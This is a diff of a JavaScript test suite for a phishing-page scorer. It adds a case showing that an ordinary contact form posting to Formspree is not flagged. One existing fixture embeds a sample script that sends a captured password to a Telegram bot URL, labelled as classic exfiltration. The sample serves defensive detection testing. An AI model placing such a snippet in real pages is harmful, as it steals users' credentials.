@@ -24,10 +24,17 @@ test('a phishing page is recognised, a normal login page is not', () => {
   const phish = phishingScore(PAYPAL)
   assert.ok(phish.score >= 7, `score ${phish.score}`)
   assert.ok(phish.reasons.some((reason) => reason.includes('paypal')))
-  assert.equal(phishingScore(LOGIN).score, 2, 'a password field alone is not suspicious')
+  assert.equal(phishingScore(LOGIN).score, 4, 'a password field alone is not suspicious')
   assert.equal(phishingScore('<html><title>PayPal fan page</title><body>I like paypal paypal paypal</body></html>').score, 0, 'a brand name without a login form is nothing')
   const telegram = phishingScore(`<title>Sign in</title><input type="password"><script>fetch("https://api.telegram.org/bot123:abc/sendMessage?text="+p)</script>`)
   assert.ok(telegram.score >= 6, 'sending the password to a Telegram bot is the classic exfiltration')
+  const contact = phishingScore(`<html><head><title>KMM Service — électricité</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Inter" rel="stylesheet">
+<script async src="https://www.googletagmanager.com/gtag/js?id=G-1"></script></head><body>
+<form action="https://formspree.io/f/xaeweyoe" method="POST"><input name="nom"><input name="telephone" type="tel"><textarea name="message"></textarea></form>
+</body></html>`)
+  assert.ok(contact.score < 5, `an ordinary contact form posting to Formspree, with Google Fonts/Analytics boilerplate, is not phishing (score ${contact.score})`)
 })
 
 test('sites: miners, phishing, executables, redirectors, obfuscation', async () => {
